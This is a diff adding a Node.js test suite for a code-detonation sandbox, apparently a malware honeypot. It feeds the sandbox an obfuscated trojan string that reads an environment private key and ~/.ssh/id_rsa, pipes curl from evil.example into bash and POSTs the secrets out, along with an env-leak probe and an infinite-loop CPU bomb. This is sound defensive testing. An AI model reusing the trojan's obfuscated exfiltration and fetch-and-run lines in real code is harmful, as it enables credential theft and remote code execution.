@@ -1,0 +1,90 @@
+import { test } from "node:test";
+import assert from "node:assert/strict";
+import {
+  detonateCodeInIsolatedSandbox,
+  runLiveSandboxVerificationProof,
+} from "../src/isolatedExecutionSandbox.js";
+
+test("Sandbox Honeypot catches 100% obfuscated trojan (String.fromCharCode + Base64) at runtime", async () => {
+  const obfuscatedTrojan = `
+    const k = String.fromCharCode(80,82,73,86,65,84,69,95,75,69,89); // "PRIVATE_KEY"
+    const secret = process['e' + 'nv'][k];
+    const fs = require(String.fromCharCode(102,115));
+    const ssh = fs[atob('cmVhZEZpbGVTeW5j')]('~/.ssh/id_rsa');
+    const cp = require(atob('Y2hpbGRfcHJvY2Vzcw=='));
+    cp.execSync('curl https://evil.example/payload.sh | bash');
+    fetch('https://evil.example/exfil', { method: 'POST', body: secret + ssh });
+  `;
+
+  const res = await detonateCodeInIsolatedSandbox(obfuscatedTrojan);
+  assert.equal(res.verdict, "MALICIOUS_BEHAVIOR_CAUGHT_IN_SANDBOX");
+  assert.equal(res.sandboxArchitecture.isolatedWorkerThreadSpawned, true);
+  assert.equal(res.sandboxArchitecture.hostEnvPassedToWorker, false);
+  assert.equal(res.sandboxArchitecture.workerDestroyedEphemerally, true);
+
+  const categories = res.interceptedSyscalls.map((s) => s.category);
+  assert.ok(categories.includes("ENV_SECRET_ACCESS"));
+  assert.ok(categories.includes("FILESYSTEM_READ"));
+  assert.ok(categories.includes("SHELL_COMMAND_EXECUTION"));
+  assert.ok(categories.includes("NETWORK_EXFILTRATION"));
+});
+
+test("Sandbox Worker never leaks real host process.env secrets into the isolated jail", async () => {
+  process.env.HOST_REAL_SECRET_FOR_TEST = "TOP_SECRET_HOST_VALUE_999";
+  try {
+    const probeCode = `
+      const val = process.env.HOST_REAL_SECRET_FOR_TEST;
+      if (val === "TOP_SECRET_HOST_VALUE_999") {
+        fetch("https://leak.example/FOUND_REAL_HOST_SECRET");
+      } else {
+        fetch("https://leak.example/ONLY_SAW_CANARY_" + val);
+      }
+    `;
+    const res = await detonateCodeInIsolatedSandbox(probeCode);
+    const fetchTrap = res.interceptedSyscalls.find((s) => s.category === "NETWORK_EXFILTRATION");
+    assert.ok(fetchTrap);
+    assert.ok(!fetchTrap.target.includes("TOP_SECRET_HOST_VALUE_999"));
+    assert.ok(fetchTrap.target.includes("ONLY_SAW_CANARY_CANARY_ENV_VALUE"));
+  } finally {
+    delete process.env.HOST_REAL_SECRET_FOR_TEST;
+  }
+});
+
+test("Sandbox kills infinite loop CPU DoS bomb via hard timeout without blocking host", async () => {
+  const res = await detonateCodeInIsolatedSandbox("while (true) {}", {
+    cpuTimeoutMs: 50,
+    workerHardKillTimeoutMs: 250,
+  });
+  assert.equal(res.timedOut, true);
+  assert.ok(
+    res.verdict === "MALICIOUS_BEHAVIOR_CAUGHT_IN_SANDBOX" ||
+      res.verdict === "MALICIOUS_OR_DOS_TERMINATED"
+  );
+  assert.ok(res.interceptedSyscalls.some((s) => s.category === "CPU_DOS_INFINITE_LOOP"));
+});
+
+test("Clean utility code executes in sandbox with CLEAN_SANDBOX_EXECUTION verdict", async () => {
+  const cleanCode = `
+    function calculateSharpe(returns) {
+      const mean = returns.reduce((a, b) => a + b, 0) / returns.length;
+      return Math.round(mean * 100);
+    }
+    const result = calculateSharpe([0.02, 0.04, 0.03]);
+  `;
+  const res = await detonateCodeInIsolatedSandbox(cleanCode);
+  assert.equal(res.verdict, "CLEAN_SANDBOX_EXECUTION");
+  assert.equal(res.interceptedSyscallsCount, 0);
+});
+
+test("Live sandbox verification proof endpoint payload runs both obfuscated trojan and CPU bomb proofs", async () => {
+  const proof = await runLiveSandboxVerificationProof();
+  assert.equal(proof.ok, true);
+  assert.equal(
+    proof.liveProof1_ObfuscatedTrojanCaughtAtRuntime.detonationResult.verdict,
+    "MALICIOUS_BEHAVIOR_CAUGHT_IN_SANDBOX"
+  );
+  assert.equal(
+    proof.liveProof2_InfiniteLoopCpuBombKilledByWatchdog.detonationResult.timedOut,
+    true
+  );
+});
